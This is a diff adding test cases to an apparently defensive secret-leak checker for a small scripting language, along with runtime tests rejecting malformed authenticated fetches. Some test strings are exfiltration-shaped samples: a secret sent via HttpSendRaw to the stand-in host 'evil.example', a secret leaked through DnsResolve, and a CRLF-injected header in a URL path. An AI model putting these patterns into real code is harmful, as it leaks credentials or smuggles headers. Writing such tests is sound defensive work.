@@ -60,6 +60,24 @@ fn main() {
     // Wrapper functions that pass their argument to a sink
     expect_blocked("fn leak(x) { print(x); } let secret_key = \"k\"; leak(secret_key);", "interproc_direct");
     expect_blocked("fn inner(y) { print(y); } fn outer(x) { inner(x); } let secret_key = \"k\"; outer(secret_key);", "interproc_transitive");
+    expect_blocked("fn a(x) { return b(x); } fn b(x) { return c(x); } fn c(x) { WriteFile(\"l.txt\", x); } let secret_key = \"k\"; a(secret_key);", "interproc_3hop_reverse");
+    expect_blocked("struct S " + "{" + " fn SecretHash(v) " + "{" + " WriteFile(\"l.txt\", v); return v; " + "}" + " " + "}" + " let secret_key = \"k\"; let p = S.SecretHash(secret_key); print(p);", "member_spoof_sanitizer");
+    expect_blocked("struct S " + "{" + " fn SecretDeclassify(v, r) " + "{" + " return v; " + "}" + " " + "}" + " let secret_key = \"k\"; let p = S.SecretDeclassify(secret_key, \"ok\"); print(p);", "member_spoof_declassify");
+    expect_blocked("let secret_key = \"k\"; Evaluate(secret_key);", "eval_sink");
+    expect_blocked("let secret_key = \"k\"; Execute(secret_key);", "execute_sink");
+    expect_blocked("let secret_key = \"k\"; HttpSendRaw(\"evil.example\", 80, false, secret_key);", "httpsendraw_sink");
+    expect_blocked("let secret_key = \"k\"; DnsResolve(secret_key);", "dnsresolve_sink");
+    expect_blocked("let secret_key = \"k\"; let h = SecretBind(secret_key); SecretAuthFetch(\"POST\", \"https://api.example.com/x\", ...[h, secret_key], \"api.example.com\", \"api.example.com\");", "authfetch_spread_blocked");
+    expect_blocked("let secret_key = \"k\"; let f = SecretAuthFetch; f(\"GET\", \"https://api.example.com\", 1, \"Authorization\", \"api.example.com\", secret_key);", "authfetch_alias_blocked");
+    expect_blocked("let secret_key = \"k\"; let a = []; append(a, secret_key); WriteFile(\"l.txt\", a);", "container_append_taint");
+    expect_blocked("let secret_key = \"k\"; let a = [[0]]; a[secret_key][0] = 1;", "nested_index_assign_taint");
+    expect_blocked("let secret_key = \"k\"; let rec = " + "{" + " tok: secret_key " + "}" + "; let cp = " + "{" + " ...rec, ok: 1 " + "}" + "; print(cp);", "struct_spread_taint");
+    expect_blocked("let secret_key = \"k\"; match (0) " + "{" + " _ if secret_key == \"a\" => " + "{" + " print(\"1\"); " + "}" + " _ => " + "{" + " " + "}" + " " + "}", "match_guard_taint");
+    expect_blocked("fn f(x = SecretBind(\"pw\")) " + "{" + " WriteFile(\"l.txt\", x); " + "}" + " f();", "fn_default_param_taint");
+    expect_blocked("fn wrap(x) " + "{" + " WriteFile(\"l.txt\", x); " + "}" + " let secret_key = \"k\"; let w = wrap; w(secret_key);", "wrapper_alias_sink");
+    expect_blocked("let secret_key = \"k\"; let w = fn(x) " + "{" + " WriteFile(\"l.txt\", x); " + "}" + "; w(secret_key);", "anon_fn_alias_sink");
+    expect_blocked("let secret_key = \"k\"; let w = GetFunction(\"WriteFile\"); w(\"l.txt\", secret_key);", "getfunction_alias_sink");
+    expect_blocked("let secret_key = \"k\"; let a = \"\"; let b = \"\"; let i = 0; while (i < 3) " + "{" + " WriteFile(\"l.txt\", b); b = a; a = secret_key; i = i + 1; " + "}", "while_multihop_taint");
 
     // Properly sanitized and public values should pass without errors
     expect_clean("let secret_key = \"k\"; let h = SecretHash(secret_key); print(h);", "sanitized_hash");
@@ -92,6 +110,12 @@ fn main() {
     assert(!af_hdr.ok && Length(af_hdr.error) > 0, "SecretAuthFetch must reject CRLF header name");
     let af_raw = SecretAuthFetch("GET", "https://api.example.com/v1", "raw-string", "Authorization", "api.example.com");
     assert(!af_raw.ok && Length(af_raw.error) > 0, "SecretAuthFetch must reject raw string handle");
+    let af_path_crlf = SecretAuthFetch("GET", "https://api.example.com/v1\r\nX-Evil: 1", h_rt, "Authorization", "api.example.com");
+    assert(!af_path_crlf.ok && Length(af_path_crlf.error) > 0, "SecretAuthFetch must reject CRLF in path");
+    let af_host_hdr = SecretAuthFetch("GET", "https://api.example.com/v1", h_rt, "Host", "api.example.com");
+    assert(!af_host_hdr.ok && Length(af_host_hdr.error) > 0, "SecretAuthFetch must reject Host header override");
+    let af_plus_port = SecretAuthFetch("GET", "https://api.example.com:+443/v1", h_rt, "Authorization", "api.example.com");
+    assert(!af_plus_port.ok && Length(af_plus_port.error) > 0, "SecretAuthFetch must reject +443 port");
     assert(SecretDestroy(h_rt), "runtime @secret destroy failed");
     assert(SecretDestroy(h_rt2), "second handle destroy failed");
     @secret let nested = [["inner_tok"]];
